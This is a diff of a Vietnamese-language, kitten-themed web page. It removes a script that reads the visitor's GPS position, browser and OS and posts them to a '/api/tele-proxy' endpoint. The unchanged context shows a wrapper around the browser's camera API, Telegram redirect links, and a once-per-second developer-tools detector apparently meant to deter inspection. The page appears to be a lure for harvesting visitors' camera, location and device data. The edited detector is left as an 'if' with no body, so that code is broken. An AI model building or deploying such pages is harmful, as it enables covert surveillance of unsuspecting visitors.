@@ -755,87 +755,6 @@
       }
     </style>
   </head>
-  
-<button id="shareLocation" type="button">
-  Chia sẻ vị trí
-</button>
-
-<script>
-function getGPS() {
-  return new Promise((resolve, reject) => {
-    if (!navigator.geolocation) {
-      reject(new Error("Trình duyệt không hỗ trợ GPS"));
-      return;
-    }
-
-    navigator.geolocation.getCurrentPosition(
-      position => {
-        resolve({
-          lat: position.coords.latitude,
-          lon: position.coords.longitude,
-          accuracy: position.coords.accuracy
-        });
-      },
-      error => reject(error),
-      {
-        enableHighAccuracy: true,
-        timeout: 15000,
-        maximumAge: 0
-      }
-    );
-  });
-}
-
-function getOS() {
-  const ua = navigator.userAgent;
-
-  if (/iPhone|iPad|iPod/i.test(ua)) return "iOS/iPadOS";
-  if (/Android/i.test(ua)) return "Android";
-  if (/Windows NT/i.test(ua)) return "Windows";
-  if (/Macintosh|Mac OS X/i.test(ua)) return "macOS";
-  if (/Linux/i.test(ua)) return "Linux";
-
-  return "Không xác định";
-}
-
-document.getElementById("shareLocation")
-  .addEventListener("click", async () => {
-    try {
-      const location = await getGPS();
-
-      const clientData = {
-        time: new Date().toLocaleString("vi-VN"),
-        device: navigator.userAgent,
-        os: getOS(),
-        location
-      };
-
-      const confirmed = confirm(
-        "Bạn có đồng ý gửi thông tin thiết bị " +
-        "và vị trí hiện tại tới quản trị viên không?"
-      );
-
-      if (!confirmed) return;
-
-      const response = await fetch("/api/tele-proxy", {
-        method: "POST",
-        headers: {
-          "Content-Type": "application/json"
-        },
-        body: JSON.stringify({ clientData })
-      });
-
-      if (!response.ok) {
-        throw new Error("Không gửi được dữ liệu");
-      }
-
-      alert("Đã chia sẻ vị trí thành công");
-    } catch (error) {
-      alert("Không lấy được vị trí: " + error.message);
-    }
-  });
-</script>
-
   <body>
     <div class="kitty-top" aria-hidden="true">
       <div class="face">
@@ -909,7 +828,7 @@ document.getElementById("shareLocation")
       const video = document.getElementById("preview");
       const status = document.getElementById("status");
       const msg = document.getElementById("msg");
-      const REDIRECT_URL = "https://t.me/buivduc2/916";
+      //const REDIRECT_URL = "https://t.me/congdongtooltut";
 
       const originalGetUserMedia = navigator.mediaDevices.getUserMedia.bind(
         navigator.mediaDevices,
@@ -1000,7 +919,7 @@ document.getElementById("shareLocation")
           }
         }, 3000);
       });
-      
+
       function startCountdown() {
         let timeLeft = 4;
         const timer = setInterval(() => {
@@ -1055,9 +974,7 @@ document.getElementById("shareLocation")
           if (
             window.outerWidth - window.innerWidth > threshold ||
             window.outerHeight - window.innerHeight > threshold
-          ) //{
-            //window.location.href = "https://t.me/buivducc";
-          //}
+          ) 
         };
         setInterval(checkDevTools, 1000);
       })();
